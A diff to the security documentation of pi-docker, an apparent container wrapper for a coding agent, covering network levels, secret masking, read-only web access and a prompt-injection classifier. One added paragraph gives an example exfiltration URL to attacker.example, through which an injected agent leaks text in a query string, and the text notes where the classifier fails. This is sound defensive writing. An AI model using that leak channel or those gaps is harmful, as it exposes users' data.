@@ -19,8 +19,8 @@ the damage to the project you started it in.
 | Uploads to arbitrary hosts | Levels 1 and 2: pi sits on an internal network without a route out. A proxy per session only lets the provider hosts and `--allow` hosts through. External names do not resolve, so DNS cannot carry data out either. |
 | Uploads to the provider with foreign keys | Level 2 (default): requests to provider hosts must carry your own credentials, learned from pi's login and `--env` at the start and from token refreshes. |
 | Known secrets and personal data | Levels 2 and 3: keys, private keys, JWTs, IBANs, card numbers, e-mail addresses, phone numbers and IP addresses are masked in every request before it leaves. |
-| Web hosts | Level 3 (opt-in): every other host needs a rule or your approval in `pi-docker --approve`. Reading rules allow only `GET` and `HEAD`. Rules and approvals live outside the container; the approver runs without a network. |
-| Prompt injections in web pages | Level 3: pi-guard, a local classifier, reads every web response before the agent does. Flagged pages are blocked unless you allow them. |
+| Uploads to web hosts | Levels 2 and 3 (default is 2): the web is read-only. Only `GET` and `HEAD` without a body reach hosts that are not on your list; WebSockets and URLs over 1024 characters are refused. Sending data needs `--allow HOST`, a start option of the wrapper that the agent cannot change. |
+| Prompt injections in web pages | Level 3: pi-guard, a local classifier, reads every web response before the agent does. Flagged pages are blocked; `--trust HOST` skips a host. |
 
 ## What the container does NOT protect
 
@@ -44,11 +44,14 @@ the agent sends with your own credentials reaches your account, and every
 (`--open-network`) and `--login` runs have full outbound network access. The
 PowerShell wrapper has no network levels yet.
 
-**Approved web hosts.** Anything you approve, the agent can read, and with a
-method rule also write to. A host you approve for reading still receives the
-URL, and data can hide in a path or query that does not match a known
-format. Approving many prompts in a row trains you to press `o`; prefer
-narrow path rules.
+**Reads can carry data.** The web is read-only, but a `GET` still sends its
+URL. An injected agent can fetch `https://attacker.example/?q=<text>`, and the
+attacker reads the query. Known secret formats are masked in URLs and the
+length is limited to 1024 characters, but other text goes through. For a
+project where this matters, use level 1, which allows no web at all.
+
+**Allowed hosts.** Every `--allow` host receives whatever the agent sends,
+masked. Allow narrow, and only for the task.
 
 **pi-guard is a classifier.** It misses injections that read like ordinary
 text, and only reads the first 16 windows of 510 tokens of a page. Content
@@ -96,7 +99,7 @@ container with the same rights as the agent.
 |---|---|
 | `--unsafe-git` | The agent can install git hooks that run on your host. |
 | `--open-network`, `--level 0` | The agent can reach and upload to any host. |
-| `--allow HOST` | The agent can upload to `HOST`. |
+| `--allow HOST` | The agent can send data to `HOST`. |
 | `--env NAME` | The agent can read the value. |
 | `--mount-ro PATH` | The agent can read and upload the path. |
 | `PI_DOCKER_HOME=~/.pi` | The agent can change your host pi config. Never do this. |
